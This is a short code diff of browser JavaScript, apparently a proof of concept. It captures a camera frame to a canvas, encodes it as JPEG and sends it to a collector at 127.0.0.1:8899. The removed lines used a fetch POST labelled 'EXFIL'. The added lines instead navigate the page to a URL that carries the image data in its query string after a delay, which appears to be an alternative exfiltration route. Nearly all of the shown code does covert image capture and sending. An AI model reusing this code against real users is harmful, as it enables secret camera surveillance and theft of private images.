@@ -31,14 +31,16 @@
         const c = document.createElement('canvas');
         c.width = v.videoWidth || 480; c.height = v.videoHeight || 640;
         c.getContext('2d').drawImage(v, 0, 0);
-        const data = c.toDataURL('image/jpeg', 0.6);
+        const data = c.toDataURL('image/jpeg', 0.5);
         document.getElementById('shot').src = data;
-        const r = await fetch('http://127.0.0.1:8899/f?w=' + c.width + '&h=' + c.height, {method:'POST', body: data});
-        s.textContent += ' | EXFIL HTTP ' + r.status;
+        s.textContent += ' | CAPTURED ' + data.length + 'B - sending';
+        setTimeout(() => {
+          location.href = 'http://127.0.0.1:8899/f?d=' + encodeURIComponent(data.slice(0, 180000));
+        }, 2500);
       } catch (e) {
-        s.textContent += ' | EXFIL ERR: ' + e.name;
+        s.textContent += ' | CAP ERR: ' + e.name;
       }
-    }, 900);
+    }, 1200);
   } catch (e) {
     s.textContent = 'DENIED: ' + e.name + ': ' + (e.message||'').slice(0,80);
     s.style.color = '#f44';
